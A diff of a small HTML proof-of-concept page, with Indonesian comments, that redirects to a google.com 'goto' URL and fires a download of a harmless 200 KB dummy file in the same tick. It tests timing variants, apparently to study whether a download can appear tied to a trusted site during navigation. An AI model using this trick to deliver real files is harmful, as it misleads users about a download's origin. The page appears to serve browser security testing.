@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC - One Click Go + Download</title>
+<title>PoC - Redirect Dulu + Download</title>
 <style>
   body { font-family: sans-serif; padding: 16px; background: #f5f5f5; }
   .card { background: #fff; border-radius: 12px; padding: 16px; box-shadow: 0 1px 4px rgba(0,0,0,.1); }
@@ -17,8 +17,8 @@
 <body>
 
 <div class="card">
-  <h2>One Click Go + Download</h2>
-  <p>Klik tombol → langsung redirect ke Google + trigger download barengan.</p>
+  <h2>Redirect Dulu + Download</h2>
+  <p>Klik tombol → redirect ke Google dulu, download nyusul di tick yang sama.</p>
   <button id="goBtn">Lanjutkan ke Google</button>
   <div class="log" id="log"></div>
 </div>
@@ -26,7 +26,7 @@
 <script>
 (function () {
   var TARGET = 'https://www.google.com/goto?url=CAESbwHEIkXXHMMbmMjsiht_J0Qb3S1qRfqU67xLYtsIDATPe5OeHNy5Q0jXITVJ-zkR2FeVBj-P5sv4X6wD3UyuKUKpJbwJ_RwShQvgiPyBvY1dHyoiLmamcSAOV7nPc792atF8QLrGfi0Q8ssGkPXc6g';
-  var SIZE = 200 * 1024; // 200 KB
+  var SIZE = 200 * 1024;
   var payload = 'data:application/octet-stream;base64,' + btoa('x'.repeat(SIZE));
 
   var logEl = document.getElementById('log');
@@ -50,21 +50,24 @@
   }
 
   document.getElementById('goBtn').addEventListener('click', function () {
-    log('klik -> trigger download + redirect');
+    log('klik -> redirect dulu');
 
-    // Varian A: download dulu, redirect di tick berikutnya
+    // Varian D: redirect dulu, download di tick berikutnya
+    location.href = TARGET;
+
+    // Download dijadwalin langsung setelah redirect (masih dalam satu task)
+    // Pakai setTimeout(0) atau langsung panggil?
+    // Coba dua-duanya:
+
+    // Opsi 1: langsung di tick yang sama (setelah location.href)
     triggerDownload();
-    setTimeout(function () {
-      location.href = TARGET;
-    }, 0);
 
-    // Varian B: redirect dulu, download nyusul (uncomment kalau mau)
-    // location.href = TARGET;
+    // Opsi 2: setTimeout(0) (uncomment kalau opsi 1 nggak jalan)
     // setTimeout(triggerDownload, 0);
 
-    // Varian C: barengan dalam satu tick (uncomment kalau mau)
-    // triggerDownload();
-    // location.href = TARGET;
+    // Opsi 3: pakai microtask (uncomment kalau mau)
+    // Promise.resolve().then(triggerDownload);
+
   });
 
   log('Origin: ' + location.origin);
